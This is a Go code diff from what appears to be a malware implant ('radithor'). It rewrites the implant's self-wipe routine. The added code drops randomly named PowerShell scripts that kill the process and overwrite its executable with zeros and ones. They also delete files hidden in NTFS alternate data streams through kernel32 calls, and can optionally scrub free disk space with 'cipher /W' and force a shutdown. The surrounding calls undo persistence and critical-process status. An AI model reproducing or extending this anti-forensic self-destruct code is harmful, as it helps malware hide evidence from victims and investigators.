@@ -4,9 +4,7 @@ import (
 	"fmt"
 	"os"
 	"path/filepath"
-	"regexp"
 	"strings"
-	"time"
 
 	"radithor/core"
 	"radithor/core/persistence"
@@ -16,6 +14,52 @@ import (
 	"github.com/horobimasu/gotils"
 )
 
+var cipherDriveScript = "" +
+	"cipher /W:%s\n" + // the drive where rad is in
+	"shutdown /s /f /t 4\n" +
+	"[System.IO.File]::Delete(%q)" // the path of this script
+
+var wipeScript = "" +
+	"sleep 1\n" +
+	"$j=%q\n" + // the path of rad
+	"kill -fo -id %d\n" + // the pid of rad
+	"attrib -h -s $j\n" +
+	"[System.IO.File]::WriteAllBytes($j,[byte[]](0x00)*(Get-Item $j).Length)\n" +
+	"[System.IO.File]::WriteAllBytes($j,[byte[]](0xFF)*(Get-Item $j).Length)\n" +
+	"%s\n" + // start <cipher drive script path> if it exists
+	"[System.IO.File]::Delete($j)\n" +
+	"[System.IO.File]::Delete(%q)" // the path of this script
+
+// all because powershell 5.1 cant do things to adss directly
+var wipeAdsScript = "" +
+	"$k = Add-Type -name n -pas -mem @'\n" +
+	"[DllImport(\"kernel32\",CharSet=CharSet.Unicode)]\n" +
+	"public static extern bool DeleteFileW(string a);\n" +
+	"[DllImport(\"kernel32\",CharSet=CharSet.Unicode)]\n" +
+	"public static extern Microsoft.Win32.SafeHandles.SafeFileHandle CreateFileW(string a,uint b,uint c,IntPtr d,uint e,uint f,IntPtr g);\n" +
+	"[DllImport(\"kernel32\")]\n" +
+	"public static extern bool WriteFile(Microsoft.Win32.SafeHandles.SafeFileHandle a,byte[] b,uint c,out uint d,IntPtr e);\n" +
+	"[DllImport(\"kernel32\")]\n" +
+	"public static extern uint SetFilePointer(Microsoft.Win32.SafeHandles.SafeFileHandle a,int b,IntPtr c,uint d);\n" +
+	"'@\n" +
+	"sleep 1\n" +
+	"$j='%s'\n" + // the path of rad
+	"kill -fo -id %d\n" + // the pid of rad
+	"$p=$k::CreateFileW($j,0x40000000,0,0,3,0,0)\n" +
+	"$u=[byte[]]::new((Get-Item $j).Length)\n" +
+	"$v=[byte[]]::new((Get-Item $j).Length)\n" +
+	"for($i=0;$i -lt $v.Length;$i++){$v[$i]=0xFF}\n" +
+	"try{\n" +
+	"$k::WriteFile($p,$u,$u.Length,[ref]$null,0)\n" +
+	"$k::SetFilePointer($p,0,[IntPtr]::Zero,0)\n" +
+	"$k::WriteFile($p,$v,$v.Length,[ref]$null,0)\n" +
+	"}\n" +
+	"finally{$p.Dispose()}\n" +
+	"%s\n" + // start <cipher drive script path> if it exists
+	"%s" + // $k::DeleteFileW on any disk files
+	"$k::DeleteFileW($j)\n" +
+	"$k::DeleteFileW('%s')" // the path of this script
+
 func Wipe(cipherDrive bool) error {
 	core.LogInfo("[Wipe] reached!")
 
@@ -23,68 +67,56 @@ func Wipe(cipherDrive bool) error {
 	funcs.SetCritical(false)
 	persistence.Unpersist()
 
-	var cipherPath string
+	var cipherPath, cipherLine string // the line of the wipe script that starts the cipher script
 
 	if cipherDrive {
-		cipherName := fmt.Sprintf("%dc.ps1", time.Now().UnixNano())
+		cipherName := fmt.Sprintf("%s.ps1", gotils.GenRandomString(6, gotils.CHARSET_ALPHABETIC))
 		cipherPath = filepath.Join(os.TempDir(), cipherName)
 
-		var cipher strings.Builder
+		cipherDriveScript = fmt.Sprintf(cipherDriveScript, filepath.VolumeName(store.ExecPath), cipherPath)
 
-		fmt.Fprintf(&cipher, "cipher /W:%s\n", filepath.VolumeName(store.ExecPath))
-		cipher.WriteString("shutdown /s /f /t 3\n")
-		fmt.Fprintf(&cipher, "[System.IO.File]::Delete(%q)", cipherPath)
-
-		err := os.WriteFile(cipherPath, []byte(cipher.String()), 0666)
+		err := os.WriteFile(cipherPath, []byte(cipherDriveScript), 0666)
 		if err != nil {
 			return err
 		}
+
+		cipherLine = fmt.Sprintf("start %s", cipherPath)
 	}
 
-	wipeName := fmt.Sprintf("%d.ps1", time.Now().UnixNano())
+	wipeName := fmt.Sprintf("%s.ps1", gotils.GenRandomString(6, gotils.CHARSET_ALPHABETIC))
 	wipePath := filepath.Join(os.TempDir(), wipeName)
 
-	var wipe strings.Builder
+	var deleteDiskFiles strings.Builder
 
-	wipe.WriteString("sleep 1\n")
-	fmt.Fprintf(&wipe, "kill -fo -id %d\n", os.Getpid())
-	fmt.Fprintf(&wipe, "attrib -h -s %q\n", store.ExecPath)
-	fmt.Fprintf(&wipe, "[System.IO.File]::WriteAllBytes(%q, [byte[]](0x00) * (Get-Item %q).Length)\n", store.ExecPath, store.ExecPath)
-	fmt.Fprintf(&wipe, "[System.IO.File]::WriteAllBytes(%q, [byte[]](0xFF) * (Get-Item %q).Length)\n", store.ExecPath, store.ExecPath)
+	if store.IsAds {
+		wipeScript = wipeAdsScript
 
-	if cipherDrive {
-		fmt.Fprintf(&wipe, "start %q", cipherPath)
+		files, err := core.GetAllDiskFiles("")
+		if err == nil {
+			for _, file := range files {
+				fmt.Fprintf(&deleteDiskFiles, "$k::DeleteFileW('%s')\n", file.Path) // remember to match $k with wipeAdsScript
+			}
+		} else {
+			core.LogWarning("[Wipe] failed to get disk files - %v", err)
+		}
 	}
 
-	fmt.Fprintf(&wipe, "[System.IO.File]::Delete(%q)\n", store.ExecPath)
-	fmt.Fprintf(&wipe, "[System.IO.File]::Delete(%q)\n", wipePath)
+	if store.DEBUG_MODE_ENABLED && !store.IsAds {
+		files, err := core.GetAllDiskFiles("")
+		if err == nil {
+			for _, file := range files {
+				os.Remove(file.Path)
+			}
+		} else {
+			core.LogWarning("[Wipe] failed to get disk files - %v", err)
+		}
+	}
 
-	err := os.WriteFile(wipePath, []byte(wipe.String()), 0666)
+	wipeScript = fmt.Sprintf(wipeScript, store.ExecPath, os.Getpid(), cipherLine, deleteDiskFiles.String(), wipePath)
+
+	err := os.WriteFile(wipePath, []byte(wipeScript), 0666)
 	if err != nil {
 		return err
-	}
-
-	if store.DEBUG_MODE_ENABLED {
-		hostName := filepath.Base(store.ExecPath)
-
-		items, err := os.ReadDir(store.ExecDir)
-		if err != nil {
-			return err
-		}
-
-		pattern := regexp.MustCompile("^" + regexp.QuoteMeta(hostName) + "_ads_[^_]+_[0-9a-f]{12}$")
-
-		for _, item := range items {
-			if item.IsDir() {
-				continue
-			}
-
-			if !pattern.MatchString(item.Name()) {
-				continue
-			}
-
-			os.Remove(filepath.Join(store.ExecDir, item.Name()))
-		}
 	}
 
 	core.RemoveMutex()
